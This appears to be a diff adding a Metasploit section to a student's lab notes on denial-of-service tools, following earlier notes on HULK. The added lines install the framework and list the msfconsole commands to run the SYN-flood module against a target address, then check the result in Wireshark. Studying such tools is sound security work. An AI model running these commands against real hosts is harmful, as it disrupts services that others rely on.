@@ -50,6 +50,17 @@ Successfully studied HULK and understood HTTP-based denial-of-service risks.
 
 4. METASPLOIT
 
+apt update 
+sudo apt install metasploit-framework -y
+msfconsole
+use auxiliary/dos/tcp/synflood
+show info 
+show options
+set RHOSTS ipaddress 
+exploit
+
+use wireshark to chekc the result
+
 Description:
 Metasploit is a penetration-testing framework used to identify and test security weaknesses. It includes auxiliary modules for security testing, including modules related to denial-of-service conditions.
 
